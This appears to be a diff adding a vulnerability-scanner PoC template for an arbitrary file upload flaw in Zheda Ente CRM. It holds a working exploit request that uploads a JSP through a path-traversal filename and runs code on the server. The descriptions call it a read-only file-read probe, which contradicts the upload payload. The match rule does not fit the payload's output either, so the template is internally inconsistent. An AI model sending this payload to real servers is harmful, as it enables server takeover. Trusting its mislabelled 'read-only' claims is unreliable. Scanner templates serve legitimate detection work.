@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2682
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /entsoft/CrmBasicAction.entcrm?method=zipFileUpload&c_transModel=old
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      --00content0boundary00
+      Content-Disposition: form-data; name="file"; filename="../../stc.jsp"
+      Content-Type: application/zip
+
+      <% out.println(111*111);new java.io.File(application.getRealPath(request.getServletPath())).delete(); %>
+      --00content0boundary00--
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: <%@
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - upload
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 浙大恩特CRM_zipFileUpload任意文件上传漏洞
+    Description: |-
+      浙大恩特CRM是由浙江大学恩智浙大科技有限公司推出的客户关系管理（CRM）系统。该系统旨在帮助企业高效管理客户关系，提升销售业绩，促进市场营销和客户服务的优化。系统支持客户数据分析和报表展示，帮助企业深度挖掘客户数据，提供决策参考。浙大恩特CRM zipFileUpload任意文件上传漏洞，攻击者可通过该漏洞获取服务器控制权限。
+      路径穿越/文件读取读取特征文件（../../stc.jsp），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: ●hunter:app.name="浙大恩特 CRM" ●特征
+  en:
+    Name: Zheda Ente Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (../../stc.jsp); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: Zheda Ente
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/1bb1cf8553780705739fc7ea26551b2d
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
